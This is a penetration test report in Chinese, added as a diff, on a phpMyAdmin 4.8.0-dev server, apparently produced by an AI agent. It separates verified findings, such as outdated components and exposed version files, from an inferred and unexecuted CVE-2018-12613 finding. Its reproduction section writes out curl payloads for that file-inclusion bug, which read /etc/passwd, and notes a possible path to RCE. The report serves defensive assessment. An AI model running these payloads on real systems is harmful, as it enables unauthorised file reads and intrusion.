@@ -1,0 +1,84 @@
+## 渗透测试报告 — pma:80
+
+### 结论（先看这段）
+
+| 档次 | 结论 |
+|---|---|
+| **已验证** | 目标为 **Apache/2.4.25 (Debian) + PHP/7.2.5 + phpMyAdmin 4.8.0-dev**，phpMyAdmin 部署在站点根路径，未登录入口直接暴露；`/package.json`、`/changelog.php` 等信息泄露文件可匿名读取。全栈三层组件均已停止官方支持（EOL）。 |
+| **推断** | phpMyAdmin **4.8.0-dev 命中 CVE-2018-12613（index.php LFI/RFI，4.8.0–4.8.0.1 受影响，4.8.1 修复）**——依据是版本号与发布时间线，**未实测**。 |
+| **无法验证** | `cve_check` 能力（verify 账本）**未授予**，拦截返回 `CAPABILITY_NOT_GRANTED`；同时 explore 账配额耗尽（`PHASE_BUDGET_EXHAUSTED`），无法继续探测其他端点。故上述 CVE 只到"推断"档，所有漏洞验证项均为 `NOT_EXECUTED`。 |
+
+---
+
+### 1. 技术栈与暴露面（已验证）
+
+**证据：**
+
+```
+nmap_scan pma --ports 80
+→ 80/tcp open  http  Apache httpd 2.4.25 ((Debian))
+
+http_probe http://pma:80/
+→ HTTP 200
+  Server: Apache/2.4.25 (Debian)
+  X-Powered-By: PHP/7.2.5
+  Set-Cookie: phpMyAdmin=<32hex>; path=/; HttpOnly
+  Set-Cookie: pma_lang=en; ...
+
+http_probe http://pma:80/package.json   → HTTP 200, Content-Type: application/json
+  { "name": "phpmyadmin", "version": "4.8.0-dev", ... }
+  Last-Modified: Thu, 21 Jun 2018 09:55:25 GMT
+
+http_probe http://pma:80/changelog.php  → HTTP 200（匿名可读）
+http_probe http://pma:80/phpmyadmin/README → HTTP 404（应用在根路径，非子目录）
+```
+
+**暴露面清单：**
+
+| 项 | 状态 | 风险 |
+|---|---|---|
+| `/` phpMyAdmin 登录页 | HTTP 200，未鉴权可达 | 暴力破解 / 默认口令面 |
+| `/package.json` | 200，暴露精确版本 `4.8.0-dev` | 指纹泄露，便于定向选 CVE |
+| `/changelog.php` | 200，匿名可读 | 版本/历史信息泄露 |
+| `X-Powered-By: PHP/7.2.5` | 响应头泄露 | 精确版本指纹 |
+| `Server: Apache/2.4.25 (Debian)` | 响应头泄露 | 精确版本 + OS 家族指纹 |
+| `phpMyAdmin` Cookie `HttpOnly` 但**无 `Secure`** | 80/tcp 明文 | 会话 Cookie 可被中间人窃取 |
+
+**版本与支持状态（依据上表指纹）：**
+- Apache httpd 2.4.25 —— Debian 9 (stretch) 自带版本，2017 年发布，Debian 9 已于 2022-06 EOL。
+- PHP 7.2.5 —— 2018-04 发布，PHP 7.2 已于 2020-11-30 EOL，不再有安全补丁。
+- phpMyAdmin 4.8.0-dev —— 2018-06 构建，当前稳定线为 5.x，4.8.0 系列早已被 4.8.1+ 取代。
+
+### 2. 推断项（有依据但未证实）
+
+**CVE-2018-12613 —— phpMyAdmin index.php 本地文件包含 / 远程文件包含**
+- **依据**：`/package.json` 明确给出 `4.8.0-dev`；该漏洞影响 4.8.0 与 4.8.0.1（含 4.7.x 分支），修复版本为 4.8.1。4.8.0-dev 的构建时间（2018-06-21）早于修复发布（2018-06-22/07-03），且该 dev 版本是漏洞引入的原始版本之一。
+- **典型危害**：`index.php?target=db_sql.php%253f%252f../` 形式的双重 URL 编码绕过白名单，读取任意文件；配合 `session.auto_start` 或可升级为 RCE。
+- **状态**：`NOT_EXECUTED` —— 无 verify 能力，未发送任何利用请求。
+
+**其他未证实风险：**
+- Apache 2.4.25 / PHP 7.2.5 各自的已知 CVE 清单：本地知识库对 `phpmyadmin` 关键词返回 0 条（该组件已被 ablation 移除），在线 `intel_lookup` 被配额拦截，因此**未查询 CVE 清单，不能断言"无已知漏洞"**。
+- 登录口令强度、SQL 注入、CSRF、phpMyAdmin 配置存储（`$cfg['AllowArbitraryServer']` 等）：未测试。
+
+### 3. 复现步骤
+
+```bash
+# 指纹
+curl -i http://pma:80/            # Server / X-Powered-By / phpMyAdmin cookie
+curl -i http://pma:80/package.json # 精确版本 4.8.0-dev
+curl -i http://pma:80/changelog.php # 匿名 200
+
+# CVE-2018-12613 验证（未执行，需 verify 能力）
+curl -i 'http://pma:80/index.php?target=db_sql.php%3f%2f../index.php'
+curl -i 'http://pma:80/index.php?target=db_sql.php%253f%252f../%252fetc%252fpasswd'
+```
+
+### 4. 未覆盖项（不能计入"无漏洞"）
+
+1. **所有 CVE 动态验证** —— `verify` 能力未授予（`CAPABILITY_NOT_GRANTED: 能力 verify 未授予`）。
+2. **端点枚举**（`/server_status`、`/phpMyAdmin/` 别名、备份文件、`.git` 等） —— explore 配额耗尽（`PHASE_BUDGET_EXHAUSTED`）。
+3. **Apache 2.4.25 / PHP 7.2.5 的 CVE 清单查询** —— 本地库无 phpmyadmin/php 相关命中、在线情报被配额拦截。
+4. **登录与鉴权面**（默认口令、暴力破解、会话固定）。
+5. 80/tcp 以外的端口未扫描（授权仅列 80）。
+
+**建议**：升级 phpMyAdmin 至 5.2.x、Apache/PHP 至受支持版本；补齐 `verify` 能力后重跑 CVE-2018-12613 验证；响应头移除 `X-Powered-By`。
